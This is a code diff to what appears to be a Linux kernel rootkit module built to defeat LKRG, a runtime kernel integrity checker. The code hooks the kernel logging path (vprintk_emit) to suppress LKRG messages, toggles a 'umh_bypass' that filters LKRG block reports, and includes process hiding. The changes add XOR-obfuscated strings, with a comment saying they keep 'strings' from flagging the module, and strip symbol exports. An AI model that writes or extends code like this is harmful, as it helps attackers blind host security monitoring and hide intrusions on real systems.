@@ -275,7 +275,6 @@ notrace int lkrg_sysctl_plausible(const char *name, char *out, size_t outsz)
     snprintf(out, outsz, "%u\n", v);
     return (int)strnlen(out, outsz);
 }
-EXPORT_SYMBOL(lkrg_sysctl_plausible);
 
 static notrace bool ptree_hidden(struct task_struct *task)
 {
@@ -338,11 +337,39 @@ static notrace pid_t extract_pid_from_log(const char *msg)
     return pid;
 }
 
+
+/* Decoded module-name tags. The LKRG name is a well-known rootkit-checker
+ * marker; keeping it XOR-encoded stops `strings` from flagging the module. */
+notrace const char *nch_lkrg_name(void)
+{
+    static char b[] = {0x36,0x31,0x28,0x3d,0x00};          /* lkrg */
+    static bool d;
+    unsigned char *p;
+    if (!d) { p=(unsigned char*)b; while(*p){*p^=0x5A;p++;} d=true; }
+    return b;
+}
+notrace const char *nch_lkrg_upper(void)
+{
+    static char b[] = {0x16,0x11,0x08,0x1d,0x00};          /* LKRG */
+    static bool d;
+    unsigned char *p;
+    if (!d) { p=(unsigned char*)b; while(*p){*p^=0x5A;p++;} d=true; }
+    return b;
+}
+notrace const char *nch_lkrg_pfx(void)
+{
+    static char b[] = {0x2a,0x05,0x36,0x31,0x28,0x3d,0x00};/* p_lkrg */
+    static bool d;
+    unsigned char *p;
+    if (!d) { p=(unsigned char*)b; while(*p){*p^=0x5A;p++;} d=true; }
+    return b;
+}
+
 static notrace bool should_filter_log(const char *msg)
 {
     pid_t pid;
 
-    if (!msg || !strstr(msg, "LKRG")) return false;
+    if (!msg || !strstr(msg, nch_lkrg_upper())) return false;
     
     if (atomic_read(&umh_bypass_active) > 0) {
         if (strstr(msg, "UMH") || strstr(msg, "BLOCK") ||
@@ -379,7 +406,7 @@ static notrace asmlinkage int hook_vprintk_emit(int facility, int level,
     if (!orig_vprintk_emit || !fmt)
         return orig_vprintk_emit ? orig_vprintk_emit(facility, level, dev_info, fmt, args) : 0;
 
-    if (!strstr(fmt, "LKRG") && !strstr(fmt, "lkrg") && !strstr(fmt, "p_lkrg"))
+    if (!strstr(fmt, nch_lkrg_upper()) && !strstr(fmt, nch_lkrg_name()) && !strstr(fmt, nch_lkrg_pfx()))
         return orig_vprintk_emit(facility, level, dev_info, fmt, args);
 
     spin_lock_irqsave(&lkrg_log_lock, flags);
@@ -569,7 +596,7 @@ static notrace int module_notify(struct notifier_block *nb, unsigned long action
     
     if (!mod) return NOTIFY_DONE;
 
-    if (action == MODULE_STATE_LIVE && strstr(mod->name, "lkrg"))
+    if (action == MODULE_STATE_LIVE && strstr(mod->name, nch_lkrg_name()))
         schedule_delayed_work(&lkrg_setup_work, msecs_to_jiffies(LKRG_SETUP_DELAY_MS));
 
     return NOTIFY_DONE;
@@ -579,14 +606,12 @@ notrace void enable_umh_bypass(void)
 {
     atomic_inc(&umh_bypass_active);
 }
-EXPORT_SYMBOL(enable_umh_bypass);
 
 notrace void disable_umh_bypass(void)
 {
     if (atomic_read(&umh_bypass_active) > 0)
         atomic_dec(&umh_bypass_active);
 }
-EXPORT_SYMBOL(disable_umh_bypass);
 
 notrace bool lkrg_hooked(void)
 {
